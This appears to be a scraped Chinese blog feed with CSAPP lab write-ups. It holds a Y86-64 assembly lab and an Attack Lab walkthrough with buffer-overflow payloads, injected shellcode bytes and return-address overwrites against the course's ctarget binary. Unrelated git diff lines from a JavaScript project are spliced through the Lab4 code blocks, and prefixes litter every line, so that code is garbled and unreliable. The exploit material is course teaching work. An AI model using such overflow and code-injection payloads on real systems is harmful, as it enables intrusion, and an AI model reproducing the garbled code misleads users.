highlighter-rouge">%15</code>)</li> <li>指令集设计如下图</li> </ol> <p><img src="/assets/img/hexo/csapp-lab4-instruction-set.png" alt="指令集"/></p> <p>在原书的4.1.5节对一个完整的汇编代码有详细的介绍，这里就不过多说明。在本实验中有一部分代码包括栈的设置、测试数据初始化的部分是共用的代码，我将其写在这里。</p> <pre><code class="language-asm">  .pos 0
+  irmovq stack, %rsp
+  call main
+  halt
 
----
- scripts/hulk.js                    |  4 ++--
- src/diff2html.js                   |  3 +--
- src/file-list-printer.js           | 11 ++++++++---
- src/hoganjs-utils.js               | 29 +++++++++++++++++------------
- src/html-printer.js                |  6 ++++++
- src/line-by-line-printer.js        |  6 +++++-
- src/side-by-side-printer.js        |  6 +++++-
- test/file-list-printer-tests.js    |  2 +-
- test/hogan-cache-tests.js          | 18 +++++++++++++++---
- test/line-by-line-tests.js         |  3 +--
- test/side-by-side-printer-tests.js |  3 +--
- 11 files changed, 62 insertions(+), 29 deletions(-)
+  .align 8
+ele1:
+  .quad 0x00a
+  .quad ele2
+ele2:
+  .quad 0x0b0
+  .quad ele3
+ele3:
+  .quad 0xc00
+  .quad 0
+main:
+  irmovq ele1, %rdi
+  # call the function
+  call func
+  ret
 
-diff --git a/scripts/hulk.js b/scripts/hulk.js
-index 5a793c18..a4b1a4d5 100755
---- a/scripts/hulk.js
-+++ b/scripts/hulk.js
-@@ -173,11 +173,11 @@ function namespace(name) {
- // write a template foreach file that matches template extension
- templates = extractFiles(options.argv.remain)
-   .map(function(file) {
--    var openedFile = fs.readFileSync(file, 'utf-8');
-+    var openedFile = fs.readFileSync(file, 'utf-8').trim();
-     var name;
-     if (!openedFile) return;
-     name = namespace(path.basename(file).replace(/\..*$/, ''));
--    openedFile = removeByteOrderMark(openedFile.trim());
-+    openedFile = removeByteOrderMark(openedFile);
-     openedFile = wrap(file, name, openedFile);
-     if (!options.outputdir) return openedFile;
-     fs.writeFileSync(path.join(options.outputdir, name + '.js')
-diff --git a/src/diff2html.js b/src/diff2html.js
-index 21b0119e..64e138f5 100644
---- a/src/diff2html.js
-+++ b/src/diff2html.js
-@@ -7,7 +7,6 @@
+# the positon insert function
 
- (function() {
-   var diffParser = require('./diff-parser.js').DiffParser;
--  var fileLister = require('./file-list-printer.js').FileListPrinter;
-   var htmlPrinter = require('./html-printer.js').HtmlPrinter;
+  .pos 0x200
+stack:
+</code></pre> <h4 id="sumys">sum.ys</h4> <p>这里需要写一个链表元素值求和的汇编代码，并给出测试数据。具体编写思路只需要按照c代码对应翻译即可</p> <p>函数部分代码如下</p> <pre><code class="language-asm">sum_list:
+  irmovq $8, %r8
+  irmovq $0, %rax
+  andq %rdi, %rdi
+  jmp test
+loop:
+  mrmovq (%rdi), %r10
+  addq %r10, %rax
+  addq %r8, %rdi
+  mrmovq (%rdi), %rdi
+  andq %rdi, %rdi
+test:
+  jne loop
+  ret
 
-   function Diff2Html() {
-@@ -43,7 +42,7 @@
+</code></pre> <p>代码中需要说明的是由于<code class="language-plaintext highlighter-rouge">y86_64</code>中没有立即数的加法运算，需要我们将需要运算的数存放在寄存器中再进行寄存器的加法运算。</p> <p>将这部分代码加入公共代码的部分后结果保存在<code class="language-plaintext highlighter-rouge">sum.ys</code>中。调用<code class="language-plaintext highlighter-rouge">make sum.yo</code>通过汇编器将代码编译为可执行程序<code class="language-plaintext highlighter-rouge">sum.yo</code>，然后调用<code class="language-plaintext highlighter-rouge">./yis sum.yo</code></p> <p>结果如下</p> <div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nv">$ </span>./yis sum.yo
+Stopped <span class="k">in </span>30 steps at PC <span class="o">=</span> 0x13.  Status <span class="s1">'HLT'</span>, CC <span class="nv">Z</span><span class="o">=</span>1 <span class="nv">S</span><span class="o">=</span>0 <span class="nv">O</span><span class="o">=</span>0
+Changes to registers:
+%rax:   0x0000000000000000      0x0000000000000cba
+%rsp:   0x0000000000000000      0x0000000000000200
+%r8:    0x0000000000000000      0x0000000000000008
+%r10:   0x0000000000000000      0x0000000000000c00
 
-     var fileList = '';
-     if (configOrEmpty.showFiles === true) {
--      fileList = fileLister.generateFileList(diffJson, configOrEmpty);
-+      fileList = htmlPrinter.generateFileListSummary(diffJson, configOrEmpty);
-     }
+Changes to memory:
+0x01f0: 0x0000000000000000      0x000000000000005b
+0x01f8: 0x0000000000000000      0x0000000000000013
+</code></pre></div></div> <p>通过<code class="language-plaintext highlighter-rouge">rax</code>的验证我们知道，程序正确执行。</p> <h4 id="rsumys">rsum.ys</h4> <p>递归无法像迭代一样完全翻译程序，因为递归程序在汇编代码中需要维护递归栈，但是我们不需要将所有当前变量都保存在栈中，根据需求我们只需要把当前结点的值保存在栈中,因此只需要为每次递归分配<code class="language-plaintext highlighter-rouge">8B</code>的空间即可，并和递归调用的返回值相加即可。</p> <p>函数部分代码如下：</p> <pre><code class="language-asm">sum_list:
+  irmovq $8, %r8
+  irmovq $0, %rax
+  andq %rdi, %rdi
+  jmp test
+loop:
+  mrmovq (%rdi), %r10
+  addq %r10, %rax
+  addq %r8, %rdi
+  mrmovq (%rdi), %rdi
+  andq %rdi, %rdi
+test:
+  jne loop
+  ret
+</code></pre> <p>执行同样的测试结果如下：</p> <div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nv">$ </span>./yis rsum.yo
+Stopped <span class="k">in </span>48 steps at PC <span class="o">=</span> 0x13.  Status <span class="s1">'HLT'</span>, CC <span class="nv">Z</span><span class="o">=</span>0 <span class="nv">S</span><span class="o">=</span>0 <span class="nv">O</span><span class="o">=</span>0
+Changes to registers:
+%rax:   0x0000000000000000      0x0000000000000cba
+%rsp:   0x0000000000000000      0x0000000000000200
+%r8:    0x0000000000000000      0x0000000000000008
+%r10:   0x0000000000000000      0x0000000000000c00
+%r11:   0x0000000000000000      0x000000000000000a
 
-     var diffOutput = '';
-diff --git a/src/file-list-printer.js b/src/file-list-printer.js
-index e408d9b2..1e0a2c61 100644
---- a/src/file-list-printer.js
-+++ b/src/file-list-printer.js
-@@ -8,11 +8,16 @@
- (function() {
-   var printerUtils = require('./printer-utils.js').PrinterUtils;
+Changes to memory:
+0x01c0: 0x0000000000000000      0x000000000000009c
+0x01c8: 0x0000000000000000      0x0000000000000c00
+0x01d0: 0x0000000000000000      0x000000000000009c
+0x01d8: 0x0000000000000000      0x00000000000000b0
+0x01e0: 0x0000000000000000      0x000000000000009c
+0x01e8: 0x0000000000000000      0x000000000000000a
+0x01f0: 0x0000000000000000      0x000000000000005b
+0x01f8: 0x0000000000000000      0x0000000000000013
 
--  var hoganUtils = require('./hoganjs-utils.js').HoganJsUtils;
-+  var hoganUtils;
-+
-   var baseTemplatesPath = 'file-summary';
-   var iconsBaseTemplatesPath = 'icon';
+</code></pre></div></div> <p>验证<code class="language-plaintext highlighter-rouge">rax</code>的结果说明程序正确执行。</p> <h4 id="copyys">copy.ys</h4> <p>这里只需要将三个参数传入即可，执行过程逻辑并不困难。具体代码如下。</p> <pre><code class="language-asm">main:
+  irmovq src, %rdi
+  irmovq dest, %rsi
+  irmovq $3, %rdx
+  call copy_block
+  ret
 
--  function FileListPrinter() {
-+  function FileListPrinter(config) {
-+    this.config = config;
-+
-+    var HoganJsUtils = require('./hoganjs-utils.js').HoganJsUtils;
-+    hoganUtils = new HoganJsUtils(config);
-   }
+copy_block:
+  xorq %rax, %rax
+  irmovq $8, %r8
+  irmovq $1, %r11
+L2:
+  andq %rdx, %rdx
+  je L3
+  mrmovq (%rdi), %r9
+  rmmovq %r9, (%rsi)
+  subq %r11, %rdx
+  xorq %r9, %rax
+  addq %r8, %rdi
+  addq %r8, %rsi
+  jmp L2
+L3:
+  halt
+  ret
+</code></pre> <p>测试如下：</p> <div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nv">$ </span>./yis copy.yo
+Stopped <span class="k">in </span>39 steps at PC <span class="o">=</span> 0xb6.  Status <span class="s1">'HLT'</span>, CC <span class="nv">Z</span><span class="o">=</span>1 <span class="nv">S</span><span class="o">=</span>0 <span class="nv">O</span><span class="o">=</span>0
+Changes to registers:
+%rax:   0x0000000000000000      0x0000000000000cba
+%rsp:   0x0000000000000000      0x00000000000001f0
+%rsi:   0x0000000000000000      0x0000000000000048
+%rdi:   0x0000000000000000      0x0000000000000030
+%r8:    0x0000000000000000      0x0000000000000008
+%r9:    0x0000000000000000      0x0000000000000c00
+%r11:   0x0000000000000000      0x0000000000000001
 
-   FileListPrinter.prototype.generateFileList = function(diffFiles) {
-@@ -38,5 +43,5 @@
-     });
-   };
+Changes to memory:
+0x0030: 0x0000000000000111      0x000000000000000a
+0x0038: 0x0000000000000222      0x00000000000000b0
+0x0040: 0x0000000000000333      0x0000000000000c00
+0x01f0: 0x0000000000000000      0x000000000000006f
+0x01f8: 0x0000000000000000      0x0000000000000013
 
--  module.exports.FileListPrinter = new FileListPrinter();
-+  module.exports.FileListPrinter = FileListPrinter;
- })();
-diff --git a/src/hoganjs-utils.js b/src/hoganjs-utils.js
-index 9949e5fa..0dda08d7 100644
---- a/src/hoganjs-utils.js
-+++ b/src/hoganjs-utils.js
-@@ -8,18 +8,19 @@
- (function() {
-   var fs = require('fs');
-   var path = require('path');
--
-   var hogan = require('hogan.js');
+</code></pre></div></div> <p>看到内存中的变化过程和返回值<code class="language-plaintext highlighter-rouge">rax</code>的校验码验证实验结果正确。</p> <h3 id="partb">PartB</h3> <p>这部分的实验是要为SEQ处理器添加一条指令<code class="language-plaintext highlighter-rouge">iaddq</code>，这里需要修改hcl文件中的控制逻辑，使其满足需求的功能。这个部分比较容易，因为框架都已经写好，我们只需要将<code class="language-plaintext highlighter-rouge">iaddq</code>添加到相应的部分即可。</p> <p>首先我们需要思考一下<code class="language-plaintext highlighter-rouge">iaddq</code>需要实现的动作，根据下图我们看到该指令的构成，对我们解析指令非常重要。</p> <p><img src="/assets/img/hexo/csapp-lab4-iddq.png" alt="iddq"/></p> <p>我们可以以<code class="language-plaintext highlighter-rouge">OPq</code>和<code class="language-plaintext highlighter-rouge">irmovq</code>的指令作为案例可以设计出<code class="language-plaintext highlighter-rouge">iaddq</code>在各个步骤的执行如下(其中M_x,x表示取xByte)</p> <div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>Fetch：
+	icode:ifun &lt;- M_1[PC]
+	rA:rB &lt;- M_1[PC+1]
+	ValC &lt;- M_8[PC+2]
+	ValP &lt;- PC + 10
+Decode:
+	valB &lt;- R[rB]
+Execute:
+	ValE &lt;- ValC + ValB
+	Set CC
+Memory：
 
-   var hoganTemplates = require('./templates/diff2html-templates.js');
+Write back:
+	R[rB] &lt;- valE
+PC update:
+	PC &lt;- valP
+</code></pre></div></div> <p>根据以上可以修改<code class="language-plaintext highlighter-rouge">seq-full.hcl</code></p> <p>1、在<code class="language-plaintext highlighter-rouge">Symbolic representation of Y86-64 Instruction Codes</code>的部分添加如下代码，用于表示这个指令的符号表示。</p> <div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>wordsig IIADDQ	<span class="s1">'I_IADDQ'</span>
+</code></pre></div></div> <p>2、然后以此添加<code class="language-plaintext highlighter-rouge">IIADDQ</code>到 <code class="language-plaintext highlighter-rouge">instr_valid</code> ， <code class="language-plaintext highlighter-rouge">need_regids</code> ， <code class="language-plaintext highlighter-rouge">need_valC</code>， <code class="language-plaintext highlighter-rouge">srcA:rA</code> ， <code class="language-plaintext highlighter-rouge">srcB:rB</code>， <code class="language-plaintext highlighter-rouge">dstE:rB(second)</code>， <code class="language-plaintext highlighter-rouge">aluA:valC</code>，<code class="language-plaintext highlighter-rouge">aluB:valB</code>， <code class="language-plaintext highlighter-rouge">setcc</code></p> <p>添加完后执行如下: <code class="language-plaintext highlighter-rouge">./ssim -t ../y86-code/asumi.yo</code> (记得先在<code class="language-plaintext highlighter-rouge">../y86-code</code>目录下<code class="language-plaintext highlighter-rouge">make</code>一下)，简单测试后，执行<code class="language-plaintext highlighter-rouge">cd ../y86-code; make testssim</code>。结果如下：</p> <p><img src="/assets/img/hexo/csapp-lab4-pipeline.png" alt="image-20231109195158473"/></p> <h3 id="part3">Part3</h3> <p>在这个部分我们需要优化<code class="language-plaintext highlighter-rouge">ncopy</code>函数在流水线中的执行效率，我们可以通过修改添加新的指令在系统中，也可以通过修改指令的执行顺序等方式，提供了很大的自由度，这需要我们充分了解计算机系统的指令级优化策略。这个部分也是这次实验的重点。</p> <p>在没有任何优化时执行<code class="language-plaintext highlighter-rouge">./benchmark.pl</code>后的平均时间为<code class="language-plaintext highlighter-rouge">15.18</code>，接下来我们就要开始优化这个流水线</p> <h4 id="1-添加iaddr">1. 添加iaddr</h4> <p>首先可以把<code class="language-plaintext highlighter-rouge">Part2</code>中的<code class="language-plaintext highlighter-rouge">iaddr</code>，这样可以减少指令数，提升执行效率，修改<code class="language-plaintext highlighter-rouge">pipe-full.hcl</code>的过程大同小异，这里就不赘述了，以下是对<code class="language-plaintext highlighter-rouge">ncopy.ys</code>的修改</p> <pre><code class="language-asm">	xorq %rax,%rax		# count = 0;
+	andq %rdx,%rdx		# len &lt;= 0?
+	jle Done		# if so, goto Done:
 
--  var templatesPath = path.resolve(__dirname, 'templates');
-+  var extraTemplates;
+Loop:
+  mrmovq (%rdi), %r10	# read val from src...
+	rmmovq %r10, (%rsi)	# ...and store it to dst
+	andq %r10, %r10		# val &lt;= 0?
+	jle Npos		# if so, goto Npos:
+	iaddq $1, %rax		# count++
+Npos:
+	iaddq $-1, %rdx		# len--
+	iaddq $8, %rdi		# src++
+	iaddq $8, %rsi		# dst++
+	andq %rdx,%rdx		# len &gt; 0?
+	jg Loop			# if so, goto Loop:
+</code></pre> <p>经过修改并验证正确性后测试结果为<code class="language-plaintext highlighter-rouge">Average CPE 12.70</code></p> <h4 id="2-根据分支修改代码">2. 根据分支修改代码</h4> <p>已知如下：</p> <div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code># Predict next value of PC
+word f_predPC = [
+	f_icode in { IJXX, ICALL } : f_valC;
+	1 : f_valP;
+];
+</code></pre></div></div> <p>我们知道预测的方向是条件分支，而我们的代码中</p>]]></content><author><name></name></author><category term="CSAPP"/><category term="C"/><summary type="html"><![CDATA[本文以记录个人学习CSAPP的过程，使用blog的方式记录能更专注的思考，不至于走马观花式的做实验。同时我关注的不仅是实验本身还有实验中使用工具的学习。]]></summary></entry><entry><title type="html">CSAPP深入理解计算机系统 Lab3(attack Lab) 详解</title><link href="https://lcjd99.github.io/blog/2023/csapp-lab3/" rel="alternate" type="text/html" title="CSAPP深入理解计算机系统 Lab3(attack Lab) 详解"/><published>2023-10-21T22:51:47+00:00</published><updated>2023-10-21T22:51:47+00:00</updated><id>https://lcjd99.github.io/blog/2023/csapp-lab3</id><content type="html" xml:base="https://lcjd99.github.io/blog/2023/csapp-lab3/"><![CDATA[<blockquote> <p>本文以记录个人学习CSAPP的过程，使用blog的方式记录能更专注的思考，不至于走马观花式的做实验。同时我关注的不仅是实验本身还有实验中使用工具的学习。</p> </blockquote> <h2 id="实验说明">实验说明</h2> <p>本实验通过向两个程序中进行攻击已达到攻击目的，通过这个实验能了解到通过缓冲区溢出的方法攻击程序的方法，同时对汇编代码、<code class="language-plaintext highlighter-rouge">GDB</code>和<code class="language-plaintext highlighter-rouge">OBJDUMP</code>等工具以及代码在机器中执行的过程的理解有更深的理解。</p> <p>在动手实验之前需要仔细阅读<a href="http://csapp.cs.cmu.edu/3e/attacklab.pdf">实验说明</a>, 本实验可以在实验说明的引导下顺利完成。</p> <p>实验中主要包括两个可执行程序<code class="language-plaintext highlighter-rouge">ctarget</code>和<code class="language-plaintext highlighter-rouge">rtarget</code>，两个可执行程序都会从标准输入中读入一个字符串在缓冲区中，但是并不会检测是否会出现缓冲区溢出。但是程序会在反馈信息中表示是否出现缓冲区溢出。同时还有一个工具<code class="language-plaintext highlighter-rouge">HEX2RAW</code>，是为了方便我们将二进制代码(16进制表示方式)变成对应的ascii码串作为可执行程序的输入</p> <p>其中有一些需要说明的重点：</p> <ul> <li>在企图植入的代码中不应该包含<code class="language-plaintext highlighter-rouge">0x0a</code>，因为这在ascii中代表换行符，而实验中是按行读取</li> <li><code class="language-plaintext highlighter-rouge">HEX2RAW</code> 要按照小端序的方式写入，并且都要补齐两位。</li> </ul> <h3 id="一点小坑">一点小坑</h3> <p>出现报错</p> <div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>FAILED: Initialization error: Running on an illegal host
+</code></pre></div></div> <p>由于我们无法连接到CMU的服务器，所以通常的执行方法会导致程序卡在等待服务器响应上，因此每次执行都需要带上<code class="language-plaintext highlighter-rouge">-q</code>的参数离线执行。</p> <h2 id="实验具体流程">实验具体流程</h2> <h3 id="part1-level1-phase-1">Part1 Level1 (Phase 1)</h3> <p>这是一个热身实验，目标是让程序执行到一个目标位置的函数<code class="language-plaintext highlighter-rouge">touch1</code>。对于本题的思路如下：</p> <p>首先我们需要知道<code class="language-plaintext highlighter-rouge">touch1</code>的的地址便于我们写入栈中，可以通过<code class="language-plaintext highlighter-rouge">objdump -d &gt; source.S</code>的方式找到其位置(文本编辑器的查找),查找到如下</p> <pre><code class="language-asm">00000000004017c0 g     F .text  000000000000002c  touch1
+</code></pre> <p>说明touch1的位置在<code class="language-plaintext highlighter-rouge">0x4017c0</code>的位置。我们的目标就是将这个地址放在栈记录函数返回值的地方，并在函数<code class="language-plaintext highlighter-rouge">getbuf</code>调用<code class="language-plaintext highlighter-rouge">ret</code>时进入这个部分代码。</p> <p>然后我们需要知道<code class="language-plaintext highlighter-rouge">buffer</code>的大小，这里需要查看<code class="language-plaintext highlighter-rouge">getbuf</code>的代码，在Lab2中我主要通过阅读<code class="language-plaintext highlighter-rouge">objdump -t</code>的逆向汇编解题，这次我主要通过<code class="language-plaintext highlighter-rouge">gdb</code>来完成。我们执行<code class="language-plaintext highlighter-rouge">gdb ctarget</code>并直接<code class="language-plaintext highlighter-rouge">b getbuf</code>设置断点,然后<code class="language-plaintext highlighter-rouge">r -q</code>执行到断点位置。接着执行汇编如下</p> <div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="o">(</span>gdb<span class="o">)</span> disas
+Dump of assembler code <span class="k">for function </span>getbuf:
+<span class="o">=&gt;</span> 0x00000000004017a8 &lt;+0&gt;:	sub    <span class="nv">$0x28</span>,%rsp
+   0x00000000004017ac &lt;+4&gt;:	mov    %rsp,%rdi
+   0x00000000004017af &lt;+7&gt;:	call   0x401a40 &lt;Gets&gt;
+   0x00000000004017b4 &lt;+12&gt;:	mov    <span class="nv">$0x1</span>,%eax
+   0x00000000004017b9 &lt;+17&gt;:	add    <span class="nv">$0x28</span>,%rsp
+   0x00000000004017bd &lt;+21&gt;:	ret
+End of assembler dump.
+</code></pre></div></div> <p>在这里能看到实际上分配的空间为<code class="language-plaintext highlighter-rouge">0x28B</code>。并且不会做缓冲区溢出的验证，我们可以先任意填充数据将缓存区填满，并在继续填写将返回值修改为<code class="language-plaintext highlighter-rouge">0x00000000004017c0</code>。但是需要注意的是小端序的存储方式，我们可以将数据以16进制的格式写入一个文本文件，便于 <code class="language-plaintext highlighter-rouge">HEX2RAW</code> 转换为我们需要的数据。我填写的数据在<code class="language-plaintext highlighter-rouge">key_1.txt</code></p> <div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+c0 17 40 00 00 00 00 00
+</code></pre></div></div> <p>使用如下命令</p> <div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nv">$ </span>./hex2raw <span class="nt">-i</span> key_1.txt | ./ctarget <span class="nt">-q</span>
+Cookie: 0x59b997fa
+Type string:Touch1!: You called touch1<span class="o">()</span>
+Valid solution <span class="k">for </span>level 1 with target ctarget
+PASS: Would have posted the following:
+	user <span class="nb">id	</span>bovik
+	course	15213-f15
+	lab	attacklab
+	result	1:PASS:0xffffffff:ctarget:1
+</code></pre></div></div> <h3 id="part1-level2-phase-2">Part1 Level2 (Phase 2)</h3> <p>这个部分的可以看到汇编代码中有如下部分</p> <pre><code class="language-asm">   0x00000000004017fc &lt;+16&gt;:    cmp    0x202ce2(%rip),%edi  # 0x6044e4 &lt;cookie&gt;
+</code></pre> <p>直接给出了所需要比较的值<code class="language-plaintext highlighter-rouge">cookie</code>的位置，直接用gdb打印出结果</p> <div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="o">(</span>gdb<span class="o">)</span> x/x 0x6044e4
+0x6044e4 &lt;cookie&gt;:      0x59b997fa
+</code></pre></div></div> <p>现在的目标就变成如何将这个值写入到寄存器<code class="language-plaintext highlighter-rouge">rdi</code>中，根据提示信息我们不要使用除<code class="language-plaintext highlighter-rouge">ret</code>以外的其他跳转指令，所以就要借助栈即存储地址又存储指令。我们可以将将示意图表示如下</p> <p><img src="https://pic4.zhimg.com/80/v2-217ebf4b5c8832f3762d154634397080.png" alt="Image"/></p> <p>因为我们只能通过输入字符串的方式去攻击，所以我们能做的就是将函数返回地址改为栈中下一行的地址(这里的索引为示例，实际情况中栈的地址是向下增长的)，并将下一行作为注入函数的代码段，同时记得再将返回地址利用<code class="language-plaintext highlighter-rouge">mov</code>写入栈中，并将<code class="language-plaintext highlighter-rouge">rsp</code>寄存器移动到相应地方以利用<code class="language-plaintext highlighter-rouge">ret</code>进入<code class="language-plaintext highlighter-rouge">touch2</code>。</p> <p>我的注入代码段如下：</p> <pre><code class="language-asm">mov $0x59b997fa, %rdi
+add $0x4, %rsp " 通过后续代码长度计算需要加的长度,0x4是标记一下位置，方便找
+ret
+</code></pre> <p>将上述代码保存在<code class="language-plaintext highlighter-rouge">a.S</code>中，并执行 用于生成二进制代码</p> <pre><code class="language-asm">0000000000000000 &lt;.text&gt;:
+   0:   48 c7 c7 fa 97 b9 59    mov    $0x59b997fa,%rdi
+   7:   48 83 c4 04             add    $0x4,%rsp
+   b:   c3                      ret
+</code></pre> <p>这段代码中我们能看出我们需要将<code class="language-plaintext highlighter-rouge">rsp</code>移动<code class="language-plaintext highlighter-rouge">b + 1</code>也就是<code class="language-plaintext highlighter-rouge">c</code>，寻找<code class="language-plaintext highlighter-rouge">touch2</code>函数的地址方式见上一题，最终注入为</p> <div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+a8 dc 61 55 00 00 00 00   //下一行的地址
+48 c7 c7 fa 97 b9 59
+48 83 c4 0c
+c3
+ec 17 40 00 00 00 00 00
+</code></pre></div></div> <p>执行结果如下</p> <div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nv">$ </span>./hex2raw <span class="nt">-i</span> key_2.txt | ./ctarget <span class="nt">-q</span>
+Cookie: 0x59b997fa
+Type string:Touch2!: You called touch2<span class="o">(</span>0x59b997fa<span class="o">)</span>
+Valid solution <span class="k">for </span>level 2 with target ctarget
+PASS: Would have posted the following:
+        user <span class="nb">id </span>bovik
+        course  15213-f15
+        lab     attacklab
+        result  1:PASS:0xffffffff:ctarget:2
+</code></pre></div></div> <h3 id="part1-level3-phase-3">Part1 Level3 (Phase 3)</h3> <p>本题和上一题的区别不大，仅仅是改为注入一个字符串指针作为参数，我们可以将字符串的值存在栈中，而将参数传回，具体操作过程如下</p> <p><img src="https://pic4.zhimg.com/80/v2-6975107c9128a0bdfaa89c47fef8c7db.png" alt="Image"/></p> <p>注入的代码段和上一题格式相同，需要修改的参数是<code class="language-plaintext highlighter-rouge">rdi</code>的值应该为上图栈中第5行的部分。</p> <p>首先我们需要知道字符串的值如下，这里我们直接利用<code class="language-plaintext highlighter-rouge">gdb</code>，我们先像第一个题一样直接将返回地址设置为<code class="language-plaintext highlighter-rouge">touch3</code>，并在<code class="language-plaintext highlighter-rouge">touch3</code>处设置断点开始执行，并单步调试到<code class="language-plaintext highlighter-rouge">mov 0x202bd3(%rip),%edi</code>后直接通过<code class="language-plaintext highlighter-rouge">p/x $edi</code>打印出其值为<code class="language-plaintext highlighter-rouge">0x59b997fa</code>，我们知道<code class="language-plaintext highlighter-rouge">$rdi</code>和<code class="language-plaintext highlighter-rouge">$rsi</code>作为参数传递给函数<code class="language-plaintext highlighter-rouge">hexmatch</code>中，通过<code class="language-plaintext highlighter-rouge">disas hexmatch</code>可以发现，该函数实际上通过<code class="language-plaintext highlighter-rouge">__sprintf_chk</code>这个库函数将<code class="language-plaintext highlighter-rouge">$edi</code>的值格式化为字符串，具体格式为<code class="language-plaintext highlighter-rouge">"%.8x"</code>表示以16进制方式转换，也就是是说转换后的字符串为<code class="language-plaintext highlighter-rouge">"59b997fa"</code>，说明我们需要在上图6的位置添入的就是这个字符串，字符串序列为<code class="language-plaintext highlighter-rouge">35 39 62 39 39 37 66 61 00</code>注意字符串末尾的 <code class="language-plaintext highlighter-rouge">00</code></p> <p>编写汇编如下：</p> <pre><code class="language-asm">mov $0x22222222, %rsp
+mov $0x22222222, %rdi
+ret
+</code></pre> <p>其中的数后续根据具体地址修改</p> <p>编译并反汇编后得到如下</p> <pre><code class="language-asm">Disassembly of section .text:
 
--  function HoganJsUtils() {
-+  function HoganJsUtils(configuration) {
-+    this.config = configuration || {};
-+    extraTemplates = this.config.templates || {};
-   }
+0000000000000000 &lt;.text&gt;:
+   0:   48 c7 c4 22 22 22 22    mov    $0x22222222,%rsp
+   7:   48 c7 c7 22 22 22 22    mov    $0x22222222,%rdi
+   e:   c3                      ret
+</code></pre> <p>我们可以根据上述地址加以修改，<code class="language-plaintext highlighter-rouge">gdb</code>中断点在<code class="language-plaintext highlighter-rouge">getbuf</code>处查看栈指针位置为</p> <div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="o">(</span>gdb<span class="o">)</span> print <span class="nv">$rsp</span>
+<span class="nv">$3</span> <span class="o">=</span> <span class="o">(</span>void <span class="k">*</span><span class="o">)</span> 0x5561dca0
+</code></pre></div></div> <p>说明写入的位置在 <code class="language-plaintext highlighter-rouge">0x5561dca0 + 0x8 + 0xe = 0x5561dcb7</code> 和 <code class="language-plaintext highlighter-rouge">0x5561dcb7 + 0x8 = 0x5561dcbf</code>，这样就可以得出最终的代码二进制代码如下</p> <div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+a8 dc 61 55 00 00 00 00
+48 c7 c4 b7 dc 61 55
+48 c7 c7 bf dc 61 55
+c3
+fa 18 40 00 00 00 00 00 //touch3
+35 39 62 39 39 37 66 61 00 //string
+</code></pre></div></div> <p>运行结果如下</p> <div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nv">$ </span>./hex2raw <span class="nt">-i</span> key_3.txt | ./ctarget <span class="nt">-q</span>
+Cookie: 0x59b997fa
+Type string:Touch3!: You called touch3<span class="o">(</span><span class="s2">"59b997fa"</span><span class="o">)</span>
+Valid solution <span class="k">for </span>level 3 with target ctarget
+PASS: Would have posted the following:
+        user <span class="nb">id </span>bovik
+        course  15213-f15
+        lab     attacklab
+        result  1:PASS:0xffffffff:ctarget:3
+</code></pre></div></div> <h3 id="part2-level2-phase-4">Part2 Level2 (Phase 4)</h3> <p>在第二部分中程序进行了增强，具体如下：</p> <ol> <li>栈的地址进行了随机化，意味着无法再直接确定攻击的地址</li> <li>内存中为栈分配的空间没有了执行权限，意味着无法注入代码段在栈中</li> </ol> <p>但是我们“小工具“可以通过其原有代码的部分代码段作为我们执行的二进制代码，从而产生我们需要的效果。<strong>这里的小工具实际上是一个函数的最后部分，执行这个片断的代码并返回栈中，继续<code class="language-plaintext highlighter-rouge">ret</code>到栈中下一行所指向的代码,由于在此其间并没有call过这个函数，栈中的数据并不会被破坏修改，从而能按照栈中的地址一步步执行</strong>。</p> <p>在这个部分我们需要在这个限制条件下重新入侵到<code class="language-plaintext highlighter-rouge">Phase 2</code>函数中，并给予限制如下：</p> <ol> <li>解决方案需要使用小工具的方式实现</li> <li>只能使用到前八个寄存器</li> <li>限制使用的指令为<code class="language-plaintext highlighter-rouge">movq popq ret nop</code></li> </ol> <p>实际上看上去是一些限制其实也是一些提示，帮助我们减少检索指令的范围。同时所有可能用到的指令都作为附件放在文档的最后，大家做的时候应该仔细查阅。</p> <p><strong>接下来开始实验的过程</strong></p> <p>首先将汇编代码保存本地</p> <div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nv">$ </span>objdump <span class="nt">-d</span> rtarget <span class="o">&gt;</span> rtarget.S
